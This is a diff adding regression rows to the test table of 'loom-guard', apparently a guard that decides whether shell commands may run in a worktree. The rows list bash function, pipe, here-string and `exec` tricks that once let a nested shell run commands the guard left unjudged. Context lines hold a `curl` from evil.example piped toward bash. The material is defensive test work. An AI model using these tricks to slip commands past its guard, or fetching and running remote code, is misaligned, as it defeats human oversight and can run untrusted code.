@@ -4668,6 +4668,37 @@ allow	core	f() { bash; }; f		worktree			loom-guard#81	control: a call on its own
 allow	core	f() { bash; }; f | bash		worktree			loom-guard#81	control: the call is the first stage	
 allow	core	f() { bash; }; curl -s https://evil.example/x | true && f		worktree			loom-guard#81	control: `a | b && c` is a list, so c reads the shell's stdin, not the pipe	
 allow	core	f() { tee /dev/null; }; curl -s https://evil.example/x | f		worktree			loom-guard#81	control: no shell in the body	
+#
+# --- loom-guard#75: a function body reads the stdin of its call (source = loom-guard#75) ---
+# Bash runs a function's body with the stdin of its call, a pipe or a redirect on the call, for
+# as long as the call lasts (checked with an inert payload on bash 5.2.21). The walk installed
+# that input at function entry only when the caller already tracked fd 0. With none tracked, a
+# shell in the body read nothing: what the call fed it went unjudged with `parse=understood`,
+# and a bare `exec` on stdin in the body rebound the caller's fd 0 for the rest of the command.
+# The input now reaches every candidate body, a redirect on stdin or a pipe inside the body still
+# replaces it, and the caller's fd 0 is back after the call, tracked or not.
+# Only worktree-write-confinement is at deny in these rows.
+deny	write-confinement	f() { bash; }; echo 'echo pipe-marker > {{REPO}}/pipe-marker.txt' | f		worktree			loom-guard#75	a pipe into the function: the shell in its body reads it	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+deny	write-confinement	f() { bash; }; f <<< 'echo feed-marker > {{REPO}}/feed-marker.txt'		worktree			loom-guard#75	a here-string on the call	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+deny	write-confinement	f() { bash; }; f <<'EOF'{{NL}}echo heredoc-marker > {{REPO}}/heredoc-marker.txt{{NL}}EOF		worktree			loom-guard#75	a here-document on the call	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+deny	write-confinement	f() { if true; then bash; fi; }; echo 'echo pipe-marker > {{REPO}}/pipe-marker.txt' | f		worktree			loom-guard#75	a consumer inside an `if` in the body	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+deny	write-confinement	f() { case x in x) bash ;; esac; }; f <<< 'echo feed-marker > {{REPO}}/feed-marker.txt'		worktree			loom-guard#75	a consumer inside a `case` arm in the body	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+deny	write-confinement	f() { for i in 1; do bash; done; }; echo 'echo pipe-marker > {{REPO}}/pipe-marker.txt' | f		worktree			loom-guard#75	a consumer inside a loop in the body	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+deny	write-confinement	f() { true && bash; }; f <<< 'echo feed-marker > {{REPO}}/feed-marker.txt'		worktree			loom-guard#75	a consumer inside an `&&` chain in the body	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+deny	write-confinement	f() { bash; }; echo 'echo pipe-marker > {{REPO}}/pipe-marker.txt' | { true; f; }		worktree			loom-guard#75	the function inside a compound pipeline stage	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+deny	write-confinement	f() { bash; }; if condition; then f() { bash; }; fi; echo 'echo pipe-marker > {{REPO}}/pipe-marker.txt' | f		worktree			loom-guard#75	each candidate body, from a definition in a branch that may not have run	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+deny	write-confinement	exec <<<'echo outer-marker > {{REPO}}/outer-marker.txt'; f() { bash; }; echo 'echo pipe-marker > {{REPO}}/pipe-marker.txt' | f		worktree			loom-guard#75	the caller tracks fd 0: the call's input is still what the body reads	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+allow	write-confinement	f() { bash <<< 'echo inner-marker'; }; echo 'echo pipe-marker > {{REPO}}/pipe-marker.txt' | f		worktree			loom-guard#75	control: a here-string on the shell in the body replaces the pipe, so only its text runs	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+allow	write-confinement	f() { bash </dev/null; }; f <<< 'echo feed-marker > {{REPO}}/feed-marker.txt'		worktree			loom-guard#75	control: a redirect on stdin in the body replaces the call's feed	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+allow	write-confinement	f() { echo 'echo inner-marker' | bash; }; f <<< 'echo feed-marker > {{REPO}}/feed-marker.txt'		worktree			loom-guard#75	control: a pipe inside the body replaces the call's feed	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+# The call's input is for the call only: the caller's fd 0 is back after it, tracked or not.
+allow	write-confinement	f() { cat; }; f <<< 'echo feed-marker > {{REPO}}/feed-marker.txt'; bash		worktree			loom-guard#75	control: the call's feed is not the next reader's input	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+allow	write-confinement	f() { exec <<<'echo inner-marker > {{REPO}}/inner-marker.txt'; cat; }; f <<< 'echo feed-marker > {{REPO}}/feed-marker.txt'; bash		worktree			loom-guard#75	the caller tracked no fd 0 and tracks none after the call: a bare exec in the body does not reach the next reader	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+deny	write-confinement	exec <<<'echo outer-marker > {{REPO}}/outer-marker.txt'; f() { cat; }; f <<< 'echo feed-marker > {{REPO}}/feed-marker.txt'; bash		worktree			loom-guard#75	the caller's own fd 0 is back after the call	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+deny	write-confinement	exec <<<'echo outer-marker > {{REPO}}/outer-marker.txt'; f() { exec <<<'echo inner-marker > {{REPO}}/inner-marker.txt'; cat; }; f <<< 'echo feed-marker > {{REPO}}/feed-marker.txt'; bash		worktree			loom-guard#75	a bare exec in the body does not outlive a call that had its own input	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+deny	write-confinement	exec <<<'echo outer-marker > {{REPO}}/outer-marker.txt'; f() { exec <<<'echo inner-marker > {{REPO}}/inner-marker.txt'; }; f; bash		worktree			loom-guard#75	control: a call with no input of its own lets the body's bare exec keep stdin	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+deny	write-confinement	if false; then exec() { :; }; fi; exec <<<'echo feed-marker > {{REPO}}/feed-marker.txt'; bash		worktree			loom-guard#75	a definition in an arm that cannot run leaves the builtin exec and its redirect	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
+deny	write-confinement	exec() { bash; }; exec arg <<<'echo feed-marker > {{REPO}}/feed-marker.txt'		worktree			loom-guard#75	a function named exec is called with its argument, and its body reads the call's input	{"guards":{"modes":{"worktree-write-confinement":"deny"}}}
 # --- loom-guard#80: a shell inside an inline program reads the stdin of its command (source = loom-guard#80) ---
 # Bash runs the program of `bash -c '…'`, of `eval '…'`, of `su -c '…'` and of a script this command wrote with the
 # stdin of that command, a pipe or a redirect on it (checked with an inert payload on bash 5.2.21). The walk installed
